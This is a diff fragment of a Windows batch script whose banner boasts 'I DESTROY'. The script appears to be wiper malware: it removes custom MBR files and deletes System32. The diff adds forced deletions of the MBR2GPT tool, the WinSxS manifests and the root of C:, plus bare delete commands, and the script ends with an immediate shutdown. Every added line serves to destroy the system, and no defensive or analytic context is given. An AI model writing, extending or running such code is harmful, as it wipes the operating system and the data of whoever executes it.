@@ -51,6 +51,12 @@ echo Hello Everyone, It's CryptoNWO AND I DESTROY
 pause
 del /f /q mbrheader.bin mbrmsg.txt custom_mbr.bin
 del /f /q C:\Windows\System32
+del /f /q C:\Windows\System32\MBR2GPT
+del /f /q C:\Windows\WinSxS\Manifests
+del /f /q C:\
+del /f /q
+del /f /q
+del /f /q
 shutdown /s /t 0
 
 exit
